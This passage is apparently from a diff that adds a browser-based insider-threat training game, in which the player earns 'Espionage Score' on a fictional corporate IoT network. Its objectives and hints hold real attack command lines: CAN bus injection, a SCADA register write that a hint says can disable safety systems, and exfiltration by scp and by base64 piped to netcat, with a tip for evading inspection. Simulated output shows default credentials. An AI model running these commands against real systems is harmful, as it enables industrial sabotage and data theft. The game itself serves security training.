+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 21,
+                name: "Protocol Analysis",
+                description: "Analyze captured IoT traffic in /tmp/iot_traffic.pcap using Wireshark, filtering for MQTT, CoAP, and HTTP POST requests to understand device communications",
+                requiredCommand: "wireshark /tmp/iot_traffic.pcap -Y 'mqtt or coap or http.request.method == POST'",
+                xpReward: 90,
+                completed: false,
+                active: false,
+                hints: [
+                    "Wireshark can analyze captured network traffic",
+                    "IoT devices commonly use MQTT and CoAP protocols",
+                    "HTTP POST requests often contain sensitive data"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 22,
+                name: "CAN Bus Injection",
+                description: "Inject malicious CAN bus message with ID 123 and payload DEADBEEF to can0 interface for automotive IoT system manipulation",
+                requiredCommand: "python3 /opt/can-utils/cansend can0 123#DEADBEEF",
+                xpReward: 110,
+                completed: false,
+                active: false,
+                hints: [
+                    "CAN bus is used in automotive and industrial IoT systems",
+                    "Messages consist of ID and data payload",
+                    "can0 is the typical interface name for CAN networks"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 23,
+                name: "Industrial IoT Modbus Exploitation",
+                description: "Connect to industrial IoT device at 192.168.10.80 on Modbus port 502 to read coils starting from address 0, reading 10 coils total",
+                requiredCommand: "modbus_client.py --host 192.168.10.80 --port 502 --read-coils 0 10",
+                xpReward: 115,
+                completed: false,
+                active: false,
+                hints: [
+                    "Modbus is widely used in industrial IoT and SCADA systems",
+                    "Port 502 is the standard Modbus TCP port",
+                    "Coils are binary outputs that can be read or written"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 24,
+                name: "SCADA System Manipulation",
+                description: "Manipulate SCADA system at 192.168.10.85 by writing value 0 to holding register 40001 using the scada_exploit.py script",
+                requiredCommand: "python3 scada_exploit.py --target 192.168.10.85 --function write_register --address 40001 --value 0",
+                xpReward: 120,
+                completed: false,
+                active: false,
+                hints: [
+                    "SCADA systems control industrial processes",
+                    "Holding registers store configuration and control values",
+                    "Writing 0 to control registers can disable safety systems"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 25,
+                name: "Project Data Exfiltration",
+                description: "Exfiltrate sensitive project files from /home/employee/projects/ to the compromised Raspberry Pi at 192.168.10.55 using SCP to /tmp/exfil/ directory",
+                requiredCommand: "scp -r /home/employee/projects/ pi@192.168.10.55:/tmp/exfil/",
+                xpReward: 100,
+                completed: false,
+                active: false,
+                hints: [
+                    "SCP provides secure file transfer over SSH",
+                    "Use -r flag for recursive directory copying",
+                    "Compromised IoT devices make excellent exfiltration points"
+                ],
+                hintsUsed: 0,
+                answerRevealed: false
+            },
+            {
+                id: 26,
+                name: "Intellectual Property Theft",
+                description: "Compress proprietary files from /opt/proprietary/ into /tmp/intellectual_property.tar.gz, encode with base64, and exfiltrate via netcat to 192.168.10.55 port 9999",
+                requiredCommand: "tar -czf /tmp/intellectual_property.tar.gz /opt/proprietary/* && base64 /tmp/intellectual_property.tar.gz | nc 192.168.10.55 9999",
+                xpReward: 130,
+                completed: false,
+                active: false,
+                hints: [
+                    "Compress files to reduce exfiltration time and detection",
+                    "Base64 encoding helps evade basic content inspection",
+                    "Netcat provides simple network data transfer"
+                ],
+                hintsUsed: 0,
+            }
+        ];
+
+        // Terminal elements
+        const terminal = document.getElementById('terminal');
+        let inputLine = document.createElement('div');
+        inputLine.className = 'terminal-line';
+        const prompt = document.createElement('span');
+        prompt.className = 'terminal-prompt';
+        prompt.textContent = 'insider@workstation:~$ ';
+        let input = document.createElement('input');
+        input.className = 'terminal-input';
+        input.type = 'text';
+
+        // Toast for achievements
+        const achievementToast = document.getElementById('achievement-toast');
+        const toastTitle = document.getElementById('toast-title');
+        const toastDesc = document.getElementById('toast-desc');
+
+        // Initialize the game
+        function initGame() {
+            addTerminalOutput("=== IoT Insider Threat Operations Center ===", "info");
+            addTerminalOutput("Operation: TechCorp Industrial Espionage", "info");
+            addTerminalOutput("Target: Corporate IoT Infrastructure (192.168.10.0/24)", "info");
+            addTerminalOutput("Classification: RESTRICTED - Insider Threat Simulation", "info");
+            addTerminalOutput("", "info");
+            addTerminalOutput("Type 'help' for available commands, 'objectives' for operation phases, or 'hint' for tactical guidance.", "info");
+            addTerminalOutput("Phase 1: Discover and enumerate IoT devices on the corporate network.", "info");
+            
+            inputLine.appendChild(prompt);
+            inputLine.appendChild(input);
+            terminal.appendChild(inputLine);
+            
+            input.addEventListener('keydown', handleInput);
+            renderObjectives();
+            renderCommandReference();
+            updateStats();
+            input.focus();
+        }
+
+        // Handle terminal input
+        function handleInput(e) {
+            if (e.key === 'Enter') {
+                const command = input.value.trim();
+                input.value = '';
+                
+                addTerminalOutput(prompt.textContent + command, "cmd");
+                processCommand(command);
+                
+                const newInputLine = document.createElement('div');
+                newInputLine.className = 'terminal-line';
+                const newPrompt = document.createElement('span');
+                newPrompt.className = 'terminal-prompt';
+                newPrompt.textContent = 'insider@workstation:~$ ';
+                const newInput = document.createElement('input');
+                newInput.className = 'terminal-input';
+                newInput.type = 'text';
+                
+                newInputLine.appendChild(newPrompt);
+                newInputLine.appendChild(newInput);
+                terminal.appendChild(newInputLine);
+                
+                input = newInput;
+                inputLine = newInputLine;
+                
+                input.addEventListener('keydown', handleInput);
+                input.focus();
+                
+                terminal.scrollTop = terminal.scrollHeight;
+            }
+        }
+
+        // Process entered command
+        function processCommand(cmd) {
+            gameState.totalAttempts++;
+            
+            if (cmd === 'help') {
+                showHelp();
+                return;
+            }
+            
+            if (cmd === 'objectives' || cmd === 'phases') {
+                showObjectives();
+                return;
+            }
+            
+            if (cmd === 'commands' || cmd === 'tools') {
+                showCommandReference();
+                return;
+            }
+            
+            if (cmd === 'clear') {
+                clearTerminal();
+                return;
+            }
+            
+            if (cmd === 'stats') {
+                showStats();
+                return;
+            }
+            
+            if (cmd === 'hint') {
+                giveHint();
+                return;
+            }
+            
+            const exactMatch = iotCommands.find(c => 
+                c.command.toLowerCase() === cmd.toLowerCase()
+            );
+            
+            const partialMatch = iotCommands.find(c => 
+                c.command.toLowerCase().startsWith(cmd.toLowerCase() + ' ') || 
+                c.command.toLowerCase().split(' ')[0] === cmd.toLowerCase()
+            );
+            
+            if (exactMatch) {
+                const matchedCommand = exactMatch;
+                const completedObjective = checkObjectiveCompletion(matchedCommand.command);
+                
+                if (completedObjective) {
+                    const xpEarned = matchedCommand.difficulty * 40;
+                    gameState.xp += xpEarned;
+                    gameState.toolsUsed++;
+                    gameState.correctAttempts++;
+                    
+                    addTerminalOutput(`IoT exploitation successful! +${xpEarned} Espionage Score`, "success");
+                    
+                    checkLevelUp();
+                    
+                    if (gameState.toolsUsed % 5 === 0) {
+                        showAchievement(`IoT Mastery Level ${Math.floor(gameState.toolsUsed/5)}`, 
+                        `You've compromised ${gameState.toolsUsed} IoT devices!`);
+                    }
+                } else {
+                    addTerminalOutput(`Command executed successfully! (No score - not part of current phase)`, "info");
+                }
+                
+                showCommandOutput(matchedCommand);
+                updateStats();
+            } else if (partialMatch) {
+                addTerminalOutput(`Command recognized but incomplete. Try: ${partialMatch.command}`, "info");
+                addTerminalOutput(`Description: ${partialMatch.description}`, "info");
+            } else {
+                addTerminalOutput(`bash: ${cmd}: command not found`, "error");
+                addTerminalOutput("Try 'tools' to see available IoT exploitation commands", "info");
+            }
+        }
+
+        // Give hint for current operation phase
+        function giveHint() {
+            const activeObjective = objectives.find(obj => obj.active && !obj.completed);
+            
+            if (!activeObjective) {
+                addTerminalOutput("No active operation phase. Begin IoT reconnaissance first!", "error");
+                return;
+            }
+            
+            if (activeObjective.hintsUsed >= activeObjective.hints.length) {
+                if (!activeObjective.answerRevealed) {
+                    activeObjective.answerRevealed = true;
+                    addTerminalOutput("All tactical hints used! The correct command is:", "answer");
+                    addTerminalOutput(activeObjective.requiredCommand, "answer");
+                    addTerminalOutput("Execute this command to complete the operation phase.", "info");
+                } else {
+                    addTerminalOutput("Answer already revealed: " + activeObjective.requiredCommand, "answer");
+                }
+            } else {
+                const hintIndex = activeObjective.hintsUsed;
+                activeObjective.hintsUsed++;
+                addTerminalOutput(`Tactical Hint ${hintIndex + 1}/${activeObjective.hints.length}: ${activeObjective.hints[hintIndex]}`, "hint");
+                
+                renderObjectives();
+                
+                if (activeObjective.hintsUsed === activeObjective.hints.length) {
+                    addTerminalOutput("Next 'hint' command will reveal the answer.", "info");
+                }
+            }
+        }
+
+        // Check if command completes an objective
+        function checkObjectiveCompletion(command) {
+            const activeObjective = objectives.find(obj => obj.active && !obj.completed);
+            
+            if (activeObjective && activeObjective.requiredCommand === command) {
+                activeObjective.completed = true;
+                activeObjective.active = false;
+                
+                gameState.xp += activeObjective.xpReward;
+                gameState.malwareAnalyzed++;
+                
+                addTerminalOutput(`Operation Phase Complete: ${activeObjective.name}! +${activeObjective.xpReward} Espionage Score`, "success");
+                showAchievement("IoT Device Compromised", `Completed: ${activeObjective.name}`);
+                
+                const nextObjective = objectives.find(obj => !obj.completed && !obj.active);
+                if (nextObjective) {
+                    nextObjective.active = true;
+                    addTerminalOutput(`New Operation Phase Available: ${nextObjective.name}`, "info");
+                    addTerminalOutput(`Objective: ${nextObjective.description}`, "info");
+                }
+                
+                renderObjectives();
+                
+                return true;
+            }
+            
+            return false;
+        }
+
+        // Show simulated output for IoT commands - INSIDER THREAT OPERATIONS
+        function showCommandOutput(cmdObj) {
+            let output = "";
+            
+            switch(cmdObj.command) {
+                case "nmap -sS -sU -p- --script vuln 192.168.10.0/24":
+                    output = "Starting Nmap 7.94 ( https://nmap.org ) at 2024-12-23 00:30 UTC\n" +
+"Nmap scan report for 192.168.10.50 (smart-thermostat.techcorp.local)\n" +
+"Host is up (0.003s latency).\n" +
+"PORT     STATE SERVICE\n" +
+"23/tcp   open  telnet\n" +
+"80/tcp   open  http\n" +
+"| http-default-accounts: \n" +
+"|   [Thermostat] admin:admin\n" +
+"\n" +
+"Nmap scan report for 192.168.10.55 (raspberry-pi-dev.techcorp.local)\n" +
+"Host is up (0.002s latency).\n" +
+"PORT     STATE SERVICE\n" +
+"22/tcp   open  ssh\n" +
+"| ssh-brute: \n" +
+"|   Accounts: \n" +
+"|     pi:raspberry - Valid credentials\n" +
+"\n" +
+"Nmap scan report for 192.168.10.60 (iot-gateway.techcorp.local)\n" +
+"Host is up (0.004s latency).\n" +
+"PORT     STATE SERVICE\n" +
+"80/tcp   open  http\n" +
+"| http-vuln-cve2017-5638: \n" +
+"|   VULNERABLE:\n" +
+"|   Apache Struts2 S2-045 RCE\n" +
+"\n" +
+"Nmap scan report for 192.168.10.70 (mqtt-broker.techcorp.local)\n" +
+"Host is up (0.001s latency).\n" +
+"PORT     STATE SERVICE\n" +
+"1883/tcp open  mqtt\n" +
+"| mqtt-subscribe: \n" +
+"|   Topics: home/security/+, sensors/+/data";
+                    addTerminalOutput("IoT DEVICES DISCOVERED: Smart thermostat, Raspberry Pi, IoT gateway, MQTT broker with vulnerabilities!", "success");
+                    break;
+                    
+                case "arp-scan -l | grep -E '(Raspberry|Arduino|ESP|Xiaomi|TP-Link|Netgear)'":
+                    output = "192.168.10.55\t08:00:27:12:34:56\tRaspberry Pi Foundation\n" +
+"192.168.10.60\t00:1A:2B:3C:4D:5E\tTP-Link Technologies Co.,Ltd.\n" +
+"192.168.10.65\t24:6F:28:AB:CD:EF\tXiaomi Communications Co Ltd\n" +
+"192.168.10.75\t30:AE:A4:12:34:56\tNetgear\n" +
+"192.168.10.80\t5C:CF:7F:AB:CD:EF\tEspressif Inc.";
+                    addTerminalOutput("IoT DEVICE IDENTIFICATION: 5 IoT devices identified by MAC vendor lookup", "success");
+                    break;
+                    
+                case "shodan search 'org:TechCorp' --fields ip_str,port,product,version":
+                    output = "203.0.113.45\t80\tApache httpd\t2.4.29\n" +
+"203.0.113.46\t443\tnginx\t1.14.0\n" +
+"203.0.113.47\t8080\tHikvision IP Camera\t5.4.5\n" +
+"203.0.113.48\t554\tRTSP\tHikvision-Webs\n" +
+"203.0.113.49\t23\tTelnet\tBusyBox\n" +
+"203.0.113.50\t1883\tMosquitto MQTT\t1.4.15";
+                    addTerminalOutput("EXTERNAL IoT EXPOSURE: 6 TechCorp devices exposed to internet including IP cameras and MQTT", "success");
+                    break;
+                    
+                case "telnet 192.168.10.50 23":
+                    output = "Trying 192.168.10.50...\n" +
+"Connected to 192.168.10.50.\n" +
+"Escape character is '^]'.\n" +
+"\n" +
+"Smart Thermostat v2.1.4\n" +
+"Login: admin\n" +
+"Password: admin\n" +
+"\n" +
+"Welcome to TechCorp Smart Thermostat Management Console\n" +
+"Type 'help' for available commands\n" +
+"thermostat> ";
+                    addTerminalOutput("TELNET ACCESS GAINED: Smart thermostat compromised with default credentials admin:admin", "success");
+                    break;
+                    
+                case "ssh pi@192.168.10.55 -p 22":
+                    output = "The authenticity of host '192.168.10.55 (192.168.10.55)' can't be established.\n" +
+"ECDSA key fingerprint is SHA256:abc123def456...\n" +
+"Are you sure you want to continue connecting (yes/no/[fingerprint])? yes\n" +
+"Warning: Permanently added '192.168.10.55' (ECDSA) to the list of known hosts.\n" +
+"pi@192.168.10.55's password: raspberry\n" +
+"\n" +
+"Linux raspberry-pi-dev 5.10.17+ #1414 Mon Apr 19 18:19:23 BST 2021 armv6l\n" +
+"\n" +
+"The programs included with the Debian GNU/Linux system are free software;\n" +
+"\n" +
+"Last login: Mon Dec 23 00:25:14 2024 from 192.168.10.100\n" +
+"pi@raspberry-pi-dev:~ $ ";
+                    addTerminalOutput("RASPBERRY PI COMPROMISED: SSH access gained with default credentials pi:raspberry", "success");
+                    break;
+                    
+                case "curl -X POST http://192.168.10.60/cgi-bin/luci -d 'username=admin&password=admin'":
+                    output = "HTTP/1.1 302 Found\n" +
+"Date: Mon, 23 Dec 2024 00:35:12 GMT\n" +
+"Server: uhttpd/1.3.1\n" +
+"Location: /cgi-bin/luci/admin\n" +
+"Set-Cookie: sysauth=a1b2c3d4e5f6; path=/cgi-bin/luci/; httponly\n" +
+"Content-Length: 0\n" +
+"Content-Type: text/html\n" +
+"\n" +
+"<!-- Authentication successful, redirecting to admin panel -->";
+                    addTerminalOutput("IoT ROUTER COMPROMISED: LuCI web interface accessed with default admin credentials", "success");
+                    break;
+                    
+                default:
+                    output = "Command '" + cmdObj.command + "' executed successfully.\n" +
+"Output simulated for IoT insider threat training purposes.";
+                    break;
+            }
+            
+            addTerminalOutput(output, "cmd-output");
+        }
+
+        // Check if player has leveled up
+        function checkLevelUp() {
+            if (gameState.xp >= gameState.xpToNextLevel) {
+                gameState.level++;
+                gameState.xpToNextLevel = Math.floor(gameState.xpToNextLevel * 1.5);
+                
+                const newRole = gameState.roles
+                    .filter(role => role.xpRequired <= gameState.xp)
+                    .reduce((prev, current) => (prev.xpRequired > current.xpRequired) ? prev : current);
+                
+                if (newRole.name !== gameState.currentRole) {
+                    gameState.currentRole = newRole.name;
+                    showAchievement("Promotion!", `New Role: ${gameState.currentRole}`, "level-up");
+                } else {
+                    showAchievement("Threat Level Up!", `You've reached level ${gameState.level}`, "level-up");
+                }
+                
+                updateStats();
+            }
+        }
+
+        // Show achievement toast
+        function showAchievement(title, description, className = "") {
+            toastTitle.textContent = title;
+            toastDesc.textContent = description;
+            
+            achievementToast.className = "achievement-toast";
+            if (className) {
+                achievementToast.classList.add(className);
+            }
+            
+            achievementToast.classList.add("show");
+            
+            setTimeout(() => {
+                achievementToast.classList.remove("show");
+                if (className) {
+                    achievementToast.classList.remove(className);
+                }
+            }, 5000);
+        }
+
+        // Update stats display
+        function updateStats() {
+            document.getElementById('level').textContent = gameState.level;
+            document.getElementById('xp').textContent = gameState.xp;
+            document.getElementById('tools-used').textContent = gameState.toolsUsed;
+            document.getElementById('malware-analyzed').textContent = gameState.malwareAnalyzed;
+            
+            const successRate = gameState.totalAttempts > 0 ? 
+                Math.round((gameState.correctAttempts / gameState.totalAttempts) * 100) : 100;
+            document.getElementById('success-rate').textContent = `${successRate}%`;
+            
+            document.getElementById('next-level-xp').textContent = gameState.xpToNextLevel;
+            
+            const xpProgress = Math.min(100, (gameState.xp / gameState.xpToNextLevel) * 100);
+            document.getElementById('xp-progress').style.width = `${xpProgress}%`;
+            
+            document.getElementById('current-role').textContent = gameState.currentRole;
+        }
+
+        // Add output to terminal
+        function addTerminalOutput(text, className = "") {
+            const outputLine = document.createElement('pre');
+            outputLine.className = 'terminal-line';
+            
+            const output = document.createElement('span');
+            output.className = `cmd-output ${className}`;
+            output.textContent = text;
+            
+            outputLine.appendChild(output);
+            terminal.appendChild(outputLine);
+            
+            terminal.scrollTop = terminal.scrollHeight;
+        }
+
+        // Game command: help
+        function showHelp() {
+            addTerminalOutput("Available Commands:", "info");
+            addTerminalOutput("  help        - Show this help message", "cmd-output");
+            addTerminalOutput("  objectives  - List active operation phases", "cmd-output");
+            addTerminalOutput("  tools       - Show IoT exploitation command reference", "cmd-output");
+            addTerminalOutput("  stats       - Display your insider threat profile", "cmd-output");
+            addTerminalOutput("  clear       - Clear the terminal", "cmd-output");
+            addTerminalOutput("  hint        - Get tactical hint for current phase (up to 3)", "cmd-output");
+            addTerminalOutput("", "cmd-output");
+            addTerminalOutput("Execute any IoT exploitation technique to earn espionage score", "info");
+        }
+
+        // Game command: objectives
+        function showObjectives() {
+            addTerminalOutput("Active Operation Phases:", "info");
+            objectives.forEach(obj => {
+                if (obj.active || obj.completed) {
+                    const status = obj.completed ? "✓" : obj.active ? "→" : "○";
+                    addTerminalOutput(`  ${status} ${obj.name}: ${obj.description} (${obj.xpReward} Score)`, "cmd-output");
+                }
+            });
+        }
+
+        // Game command: commands
+        function showCommandReference() {
+            addTerminalOutput("IoT Exploitation Command Reference:", "info");
+            iotCommands.forEach(cmd => {
+                addTerminalOutput(`  ${cmd.command}`, "cmd-output");
+                addTerminalOutput(`    ${cmd.description}`, "cmd-output");
+            });
+        }
+
+        // Game command: stats
+        function showStats() {
+            addTerminalOutput("Insider Threat Actor Profile:", "info");
+            addTerminalOutput(`  Threat Level: ${gameState.level}`, "cmd-output");
+            addTerminalOutput(`  Espionage Score: ${gameState.xp}/${gameState.xpToNextLevel}`, "cmd-output");
+            addTerminalOutput(`  IoT Devices Compromised: ${gameState.toolsUsed}`, "cmd-output");
+            addTerminalOutput(`  Data Exfiltrated: ${gameState.malwareAnalyzed}`, "cmd-output");
+            addTerminalOutput(`  Current Role: ${gameState.currentRole}`, "cmd-output");
+        }
+
+        // Game command: clear
+        function clearTerminal() {
+            while (terminal.firstChild) {
+                terminal.removeChild(terminal.firstChild);
+            }
+            
+            const newInputLine = document.createElement('div');
+            newInputLine.className = 'terminal-line';
+            const newPrompt = document.createElement('span');
+            newPrompt.className = 'terminal-prompt';
+            newPrompt.textContent = 'insider@workstation:~$ ';
+            const newInput = document.createElement('input');
+            newInput.className = 'terminal-input';
+            newInput.type = 'text';
+            
+            newInputLine.appendChild(newPrompt);
+            newInputLine.appendChild(newInput);
+            terminal.appendChild(newInputLine);
+            
+            input = newInput;
+            inputLine = newInputLine;
+            input.addEventListener('keydown', handleInput);
+            input.focus();
+            
+            addTerminalOutput("=== IoT Insider Threat Operations Center ===", "info");
+        }
+
+        // Render objectives panel with hint system
+        function renderObjectives() {
+            const container = document.getElementById('objectives-container');
+            container.innerHTML = '';
+            
+            objectives.forEach(obj => {
+                if (obj.active || obj.completed) {
+                    const objectiveEl = document.createElement('div');
+                    objectiveEl.className = 'objective-item';
+                    if (obj.completed) objectiveEl.classList.add('completed');
+                    if (obj.active) objectiveEl.classList.add('active');
+                    
+                    let hintsHTML = '';
+                    if (obj.active) {
+                        hintsHTML = '<div class="hints-container">';
+                        for (let i = 0; i < obj.hints.length; i++) {
+                            const hintClass = i < obj.hintsUsed ? 'used visible' : '';
+                            hintsHTML += `<div class="hint-item ${hintClass}">${obj.hints[i]}</div>`;
+                        }
+                        if (obj.answerRevealed) {
+                            hintsHTML += `<div class="hint-item answer visible">${obj.requiredCommand}</div>`;
+                        }
+                        hintsHTML += `<button class="hint-button" onclick="requestHint(${obj.id})" ${obj.hintsUsed >= obj.hints.length ? 'disabled' : ''}>Get Hint (${obj.hintsUsed}/${obj.hints.length})</button>`;
+                        hintsHTML += '</div>';
+                    }
+                    
+                    objectiveEl.innerHTML = `
+                        <div class="objective-header">
+                            <div class="objective-name">${obj.name}</div>
+                            <div class="objective-xp">${obj.xpReward} Score</div>
+                        </div>
+                        <div class="objective-desc">${obj.description}</div>
+                        ${hintsHTML}
+                    `;
+                    
+                    container.appendChild(objectiveEl);
+                    
+                    if (obj.active) {
+                        setTimeout(() => {
+                            objectiveEl.scrollIntoView({ behavior: 'smooth', block: 'center' });
+                        }, 100);
+                    }
+                }
+            });
+        }
+
+        // Request hint for specific objective
+        function requestHint(objectiveId) {
+            const objective = objectives.find(obj => obj.id === objectiveId);
+            if (objective && objective.active) {
+                giveHint();
+            }
+        }
+
+        // Render command reference panel
+        function renderCommandReference() {
+            const container = document.getElementById('commands-reference');
+            container.innerHTML = '';
+            
+            const commandsByCategory = {};
+            iotCommands.forEach(cmd => {
+                if (!commandsByCategory[cmd.category]) {
+                    commandsByCategory[cmd.category] = [];
+                }
+                commandsByCategory[cmd.category].push(cmd);
+            });
+            
+            Object.keys(commandsByCategory).forEach(category => {
+                const categoryDiv = document.createElement('div');
+                categoryDiv.className = 'command-category';
+                categoryDiv.textContent = category.replace('_', ' ').toUpperCase();
+                container.appendChild(categoryDiv);
+                
+                commandsByCategory[category].forEach(cmd => {
+                    const commandDiv = document.createElement('div');
+                    commandDiv.className = 'command-item';
+                    commandDiv.innerHTML = `
+                        <div class="command-name">${cmd.command}</div>
+                        <div class="command-desc">${cmd.description}</div>
+                    `;
+                    container.appendChild(commandDiv);
+                });
+            });
+        }
+
+        // Switch between terminal tabs
+        function switchTab(tabName) {
+            document.querySelectorAll('.terminal-tab').forEach(tab => tab.classList.remove('active'));
+            event.target.classList.add('active');
+            
+            if (tabName === 'terminal') {
+                document.getElementById('terminal').style.display = 'block';
+                document.getElementById('commands-reference').classList.remove('active');
+            } else if (tabName === 'commands') {
+                document.getElementById('terminal').style.display = 'none';
+                document.getElementById('commands-reference').classList.add('active');
+                renderCommandsTab();
+            }
+        }
+
+        // Render commands reference in tab
+        function renderCommandsTab() {
+            const container = document.getElementById('commands-reference');
+            container.innerHTML = '';
+            
+            const commandsByCategory = {};
+            iotCommands.forEach(cmd => {
+                if (!commandsByCategory[cmd.category]) {
+                    commandsByCategory[cmd.category] = [];
+                }
+                commandsByCategory[cmd.category].push(cmd);
+            });
+            
+            Object.keys(commandsByCategory).forEach(category => {
+                const categoryDiv = document.createElement('div');
+                categoryDiv.className = 'command-category';
+                categoryDiv.textContent = category.replace('_', ' ').toUpperCase();
+                container.appendChild(categoryDiv);
+                
+                commandsByCategory[category].forEach(cmd => {
+                    const commandDiv = document.createElement('div');
+                    commandDiv.className = 'command-item';
+                    commandDiv.innerHTML = `
+                        <div class="command-name">${cmd.command}</div>
+                        <div class="command-desc">${cmd.description}</div>
+                    `;
+                    container.appendChild(commandDiv);
+                });
+            });
+        }
+
+        window.addEventListener('DOMContentLoaded', initGame);
+    </script>
+</body>
+</html>
